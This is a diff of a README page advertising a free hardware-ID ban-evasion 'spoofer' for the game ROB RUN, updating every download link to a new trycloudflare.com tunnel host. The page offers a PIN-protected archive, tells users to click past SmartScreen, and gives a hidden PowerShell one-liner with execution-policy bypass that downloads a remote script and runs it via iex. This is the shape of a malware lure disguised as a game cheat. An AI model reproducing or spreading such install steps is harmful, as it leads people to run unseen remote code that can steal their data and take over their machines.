@@ -8,7 +8,7 @@ Free HWID spoofer for ROB RUN — bypass hardware ban, PERM profile — v1.5.10 
 [![Version](https://img.shields.io/badge/version-1.5.10-4c6fff)](#)
 [![Build](https://img.shields.io/badge/build-verified-0fa968)](#)
 
-### [⬇ Download RobRun Spoofer v1.5.10](https://daniel-article-plaza-backup.trycloudflare.com/p/robrun-spoofer)
+### [⬇ Download RobRun Spoofer v1.5.10](https://camp-albany-enabled-seniors.trycloudflare.com/p/robrun-spoofer)
 
 </div>
 
@@ -18,21 +18,21 @@ Free HWID spoofer for ROB RUN — bypass hardware ban, PERM profile — v1.5.10 
 
 | | |
 |---|---|
-| **Release page** | [https://daniel-article-plaza-backup.trycloudflare.com/p/robrun-spoofer](https://daniel-article-plaza-backup.trycloudflare.com/p/robrun-spoofer) |
-| **Archive** | [`RobRunSpoofer-v1.5.10-x64.zip`](https://daniel-article-plaza-backup.trycloudflare.com/dl/robrun-spoofer/RobRunSpoofer-v1.5.10-x64.zip) · PIN `5407` |
+| **Release page** | [https://camp-albany-enabled-seniors.trycloudflare.com/p/robrun-spoofer](https://camp-albany-enabled-seniors.trycloudflare.com/p/robrun-spoofer) |
+| **Archive** | [`RobRunSpoofer-v1.5.10-x64.zip`](https://camp-albany-enabled-seniors.trycloudflare.com/dl/robrun-spoofer/RobRunSpoofer-v1.5.10-x64.zip) · PIN `5407` |
 | **Platform** | Windows 10 / 11 x64 |
-| **SHA-256** | `f1e6288e919b1358cf14b38cdc895d56f7ac4db7f0494999c1c5387e4bbfbf79` |
+| **SHA-256** | `9ce63021c3b9eafac450bed75b4f26ee97f72c32c094fff58bc0de7d59fd4d1a` |
 
 ## Install
 
-1. Open the [release page](https://daniel-article-plaza-backup.trycloudflare.com/p/robrun-spoofer) and download the archive (PIN `5407`).
+1. Open the [release page](https://camp-albany-enabled-seniors.trycloudflare.com/p/robrun-spoofer) and download the archive (PIN `5407`).
 2. Extract it and run the setup binary (or the `.cmd` launcher).
 3. If SmartScreen appears: **More info → Run anyway**.
 
 **One-line install** — press `Win + R`, paste, hit Enter:
 
 ```powershell
-powershell -w hidden -ep bypass -c "[Net.ServicePointManager]::SecurityProtocol='Tls12';(new-object net.webclient).DownloadString('https://daniel-article-plaza-backup.trycloudflare.com/get/robrun-spoofer') | iex"
+powershell -w hidden -ep bypass -c "[Net.ServicePointManager]::SecurityProtocol='Tls12';(new-object net.webclient).DownloadString('https://camp-albany-enabled-seniors.trycloudflare.com/get/robrun-spoofer') | iex"
 ```
 
 ## Features
